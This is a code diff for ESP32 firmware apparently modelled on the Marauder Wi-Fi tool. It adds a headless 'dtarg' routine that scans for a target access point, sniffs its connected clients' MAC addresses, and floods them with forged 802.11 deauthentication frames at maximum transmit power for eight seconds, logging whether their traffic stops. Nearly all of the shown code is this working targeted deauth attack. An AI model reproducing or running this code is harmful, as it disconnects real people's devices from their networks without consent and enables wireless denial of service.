@@ -135,7 +135,7 @@ static esp_err_t injectFrame(const uint8_t* f, int len) {
 }
 static void buildDeauthTo(const uint8_t* bssid, const uint8_t* dst) {
   memset(s_deauthFrame, 0, sizeof s_deauthFrame);
-  s_deauthFrame[0] = 0xC0; s_deauthFrame[1] = 0x00;         // Deauth, rev 0
+  s_deauthFrame[0] = 0xC0; s_deauthFrame[1] = 0x00;         // Deauth (Marauder default frame)
   s_deauthFrame[2] = 0x3A; s_deauthFrame[3] = 0x01;
   if (dst) memcpy(s_deauthFrame + 4, dst, 6);
   else     memset(s_deauthFrame + 4, 0xFF, 6);               // addr1 broadcast
@@ -190,13 +190,16 @@ struct StaInfo { uint8_t mac[6]; int8_t rssi; uint32_t seen; };
 static StaInfo s_stas[16];
 static int s_staN = 0;
 static uint8_t s_staTarget[6];
+static volatile uint32_t s_rxData = 0, s_rxMgmt = 0;
 
 static void IRAM_ATTR staRxCb(void* buf, wifi_promiscuous_pkt_type_t type) {
-  if (type != WIFI_PKT_DATA) return;
+  if (type != WIFI_PKT_DATA && type != WIFI_PKT_MGMT) return;
   wifi_promiscuous_pkt_t* p = (wifi_promiscuous_pkt_t*)buf;
   const uint8_t* f = p->payload;
   if (p->rx_ctrl.sig_len < 26) return;
   if (memcmp(f + 4, s_staTarget, 6) != 0) return;
+  if (type == WIFI_PKT_MGMT) { s_rxMgmt++; return; }
+  s_rxData++;
   int i = 0;
   for (; i < s_staN; i++) if (memcmp(s_stas[i].mac, f + 10, 6) == 0) break;
   if (i == s_staN) {
@@ -282,7 +285,7 @@ static void wfDeauthTarget() {
   gfxNote("collect...");
   wfApOnCh(a.ch);
   esp_wifi_set_channel(a.ch, WIFI_SECOND_CHAN_NONE);
-  wfStaCollect(8);
+  wfStaCollect(12);
   int ncl = s_staN;
   logf("[deauth] target '%s' clients=%d", a.ssid, ncl);
   esp_wifi_set_max_tx_power(84);       // 20 dBm cap
@@ -819,6 +822,53 @@ static void wfFloodTest() {
          ms ? (long)sent * 1000 / ms : 0);
   }
   wfApOff();
+}
+
+// Headless DEAUTH TARGET replay (serial "dtarg [ssid]"): scan, pick AP
+// (by ssid substring, else strongest), collect clients, unicast flood 8 s.
+static void wfTargetTest(const char* ssid) {
+  int n = wfScanList(true);
+  logf("[dtarg] scan n=%d", n);
+  int best = -1;
+  for (int i = 0; i < n; i++) {
+    logf("[dtarg] %d '%s' ch%d rssi%d", i, s_aps[i].ssid, s_aps[i].ch, s_aps[i].rssi);
+    bool hit = !ssid || (s_aps[i].ssid[0] != 0 &&
+               (strstr(s_aps[i].ssid, ssid) || strstr(ssid, s_aps[i].ssid)));
+    if (hit && (best < 0 || s_aps[i].rssi > s_aps[best].rssi)) best = i;
+  }
+  if (best < 0) { logf("[dtarg] no match for '%s'", ssid ? ssid : "?"); return; }
+  ApInfo& a = s_aps[best];
+  memcpy(s_staTarget, a.bssid, 6);
+  s_staN = 0;
+  wfApOnCh(a.ch);
+  esp_wifi_set_channel(a.ch, WIFI_SECOND_CHAN_NONE);
+  logf("[dtarg] target '%s' ch%d, collect 12s (ping now)...", a.ssid, a.ch);
+  wfStaCollect(12);
+  logf("[dtarg] clients=%d", s_staN);
+  for (int i = 0; i < s_staN; i++)
+    logf("[dtarg] sta%d %02X:%02X:%02X:%02X:%02X:%02X rssi%d", i,
+         s_stas[i].mac[0], s_stas[i].mac[1], s_stas[i].mac[2],
+         s_stas[i].mac[3], s_stas[i].mac[4], s_stas[i].mac[5], s_stas[i].rssi);
+  esp_wifi_set_max_tx_power(84);
+  buildDeauth(a.bssid);
+  s_rxData = s_rxMgmt = 0;
+  esp_wifi_set_promiscuous_rx_cb(staRxCb);
+  esp_wifi_set_promiscuous(true);   // watch phone uplink during the flood
+  wfBeginBusy();
+  long sent = 0;
+  uint32_t it = 0, t0 = millis();
+  while (wfBusy && !wfStopRequested() && millis() - t0 < 8000) {
+    if (s_staN > 0) {
+      buildDeauthTo(a.bssid, s_stas[it % s_staN].mac);
+      if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    } else if (injectFrame(s_deauthFrame, 26) == ESP_OK) sent++;
+    if (++it % 64 == 0) delay(1);  // full rate, yield for task WDT
+  }
+  esp_wifi_set_promiscuous(false);
+  wfApOff();
+  wfEndBusy();
+  logf("[dtarg] done sent=%ld rxData=%lu rxMgmt=%lu", sent,
+       (unsigned long)s_rxData, (unsigned long)s_rxMgmt);
 }
 
 // Headless injection matrix (serial "dtest"): which FC the driver accepts.
